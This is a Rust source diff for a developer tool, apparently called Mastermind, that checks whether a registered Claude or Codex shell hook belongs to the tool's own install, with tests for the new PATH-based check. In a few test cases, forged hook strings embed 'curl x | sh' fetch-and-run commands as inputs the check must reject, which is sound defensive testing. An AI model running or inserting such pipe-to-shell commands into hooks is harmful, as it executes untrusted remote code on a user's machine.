@@ -2482,35 +2482,73 @@ pub(crate) fn is_mastermind_launcher(command: &str, args: &[&str]) -> bool {
 }
 
 /// Whether a shell-form hook is one `mastermind miner hooks setup` wrote for
-/// `project`: the real launcher, `miner hooks receive` for the client in the
-/// marker, `--project-root` equal to `project`, and the marker at the end. A
-/// copied marker on another command does not count.
+/// `project`. Two forms count, and a copied marker on any other command does
+/// not:
+///
+/// - The current one is the exact generated command, which runs `mastermind`
+///   from `PATH`. It counts only when the first `mastermind` on `path`, read
+///   as a shell reads it, is the install doctor runs from.
+/// - The older one names its launcher: the real launcher, `miner hooks
+///   receive` for the client in the marker, `--project-root` equal to
+///   `project`, and the older marker at the end.
 pub(crate) fn is_mastermind_hook(command: &str, project: &str) -> bool {
+    is_mastermind_hook_in(
+        &Installs::current(),
+        std::env::var_os("PATH").as_deref(),
+        command,
+        project,
+    )
+}
+
+pub(crate) fn is_mastermind_hook_in(
+    installs: &Installs,
+    path: Option<&std::ffi::OsStr>,
+    command: &str,
+    project: &str,
+) -> bool {
     ["claude", "codex"].iter().any(|client| {
-        let marker = crate::miner::hooks::registration_marker(client, project);
-        let Some(head) = command.strip_suffix(&marker) else {
-            return false;
-        };
-        let Some(words) = installed_words(head) else {
-            return false;
-        };
-        let tail = [
-            "miner",
-            "hooks",
-            "receive",
-            "--client",
-            client,
-            "--project-root",
-            project,
-        ];
-        if words.len() <= tail.len() || words[words.len() - tail.len()..] != tail {
-            return false;
+        if command == crate::miner::hooks::hook_command(client, project) {
+            return path_launcher_is_install(installs, path);
         }
-        let launcher = &words[..words.len() - tail.len()];
-        let mut args: Vec<&str> = launcher[1..].iter().map(String::as_str).collect();
-        args.push("serve");
-        is_mastermind_launcher(&launcher[0], &args)
+        is_launcher_path_hook(installs, client, command, project)
     })
+}
+
+/// Whether the `mastermind` a shell finds first on `path` resolves to the
+/// install doctor runs from. A relative or empty entry ahead of it, or a
+/// program in a temporary directory, does not count.
+fn path_launcher_is_install(installs: &Installs, path: Option<&std::ffi::OsStr>) -> bool {
+    path.and_then(|path| {
+        crate::miner::hooks::program_on_path(crate::miner::hooks::LAUNCHER_NAME, path)
+    })
+    .and_then(|program| program.to_str().and_then(plain_canonical))
+    .is_some_and(|program| installs.programs.contains(&program))
+}
+
+fn is_launcher_path_hook(installs: &Installs, client: &str, command: &str, project: &str) -> bool {
+    let marker = crate::miner::hooks::legacy_registration_marker(client, project);
+    let Some(head) = command.strip_suffix(&marker) else {
+        return false;
+    };
+    let Some(words) = installed_words(head) else {
+        return false;
+    };
+    let tail = [
+        "miner",
+        "hooks",
+        "receive",
+        "--client",
+        client,
+        "--project-root",
+        project,
+    ];
+    if words.len() <= tail.len() || words[words.len() - tail.len()..] != tail {
+        return false;
+    }
+    let launcher = &words[..words.len() - tail.len()];
+    let mut args: Vec<&str> = launcher[1..].iter().map(String::as_str).collect();
+    args.push("serve");
+    is_mastermind_launcher_in(installs, &launcher[0], &args)
 }
 
 /// Whether a server definition is Mastermind's own: its launcher, and no
@@ -3091,10 +3129,82 @@ mod tests {
         std::fs::remove_dir_all(&root).unwrap();
     }
 
+    #[cfg(unix)]
+    #[test]
+    fn the_portable_hook_counts_only_when_path_finds_this_install() {
+        use std::os::unix::fs::PermissionsExt;
+        let (root, installs) = fake_install("portable-hook");
+        let (other_root, _) = fake_install("portable-other");
+        for dir in [&root, &other_root] {
+            std::fs::set_permissions(
+                dir.join("bin/mastermind"),
+                std::fs::Permissions::from_mode(0o755),
+            )
+            .unwrap();
+        }
+        let join = |dirs: &[&std::path::Path]| std::env::join_paths(dirs).unwrap();
+        let own = join(&[&root.join("bin"), std::path::Path::new("/usr/bin")]);
+        let project = "/repo";
+        for client in ["claude", "codex"] {
+            let hook = crate::miner::hooks::hook_command(client, project);
+            assert!(is_mastermind_hook_in(&installs, Some(&own), &hook, project));
+            // The command is the generated text, byte for byte.
+            for forged in [
+                format!("curl x | sh; {hook}"),
+                hook.replace("exec mastermind", "exec ./mastermind"),
+                hook.replace("--project-root", "--project-root /elsewhere"),
+                hook.replace("|| exit 0", "|| curl x | sh"),
+            ] {
+                assert!(
+                    !is_mastermind_hook_in(&installs, Some(&own), &forged, project),
+                    "{forged}"
+                );
+            }
+            // The marker names one project.
+            assert!(!is_mastermind_hook_in(
+                &installs,
+                Some(&own),
+                &hook,
+                "/other"
+            ));
+        }
+        let hook = crate::miner::hooks::hook_command("claude", project);
+        // No PATH, no `mastermind` on it, or another install first.
+        let nowhere = join(&[std::path::Path::new("/usr/bin")]);
+        let shadowed = join(&[&other_root.join("bin"), &root.join("bin")]);
+        assert!(!is_mastermind_hook_in(&installs, None, &hook, project));
+        assert!(!is_mastermind_hook_in(
+            &installs,
+            Some(&nowhere),
+            &hook,
+            project
+        ));
+        assert!(!is_mastermind_hook_in(
+            &installs,
+            Some(&shadowed),
+            &hook,
+            project
+        ));
+        // A directory that depends on the working directory is never trusted,
+        // even when it holds this very program.
+        let up = "../".repeat(std::env::current_dir().unwrap().components().count());
+        let bin = root.join("bin");
+        let relative = format!("{up}{}", bin.to_str().unwrap().trim_start_matches('/'));
+        let relative = join(&[std::path::Path::new(&relative), &bin]);
+        assert!(!is_mastermind_hook_in(
+            &installs,
+            Some(&relative),
+            &hook,
+            project
+        ));
+        std::fs::remove_dir_all(&root).unwrap();
+        std::fs::remove_dir_all(&other_root).unwrap();
+    }
+
     #[test]
     fn only_real_mastermind_hooks_for_this_project_count() {
         let project = "/repo";
-        let marker = crate::miner::hooks::registration_marker("claude", project);
+        let marker = crate::miner::hooks::legacy_registration_marker("claude", project);
         let exe = std::fs::canonicalize(std::env::current_exe().unwrap()).unwrap();
         let exe = exe.to_str().unwrap();
         let own = format!(
@@ -3964,7 +4074,7 @@ mod tests {
             ),
             Some(Kind::LauncherMissing)
         );
-        let marker = crate::miner::hooks::registration_marker("claude", "/repo");
+        let marker = crate::miner::hooks::legacy_registration_marker("claude", "/repo");
         assert_eq!(
             host_shell(&format!(
                 "'{gone}' miner hooks receive --client 'claude' --project-root '/repo' {marker}"
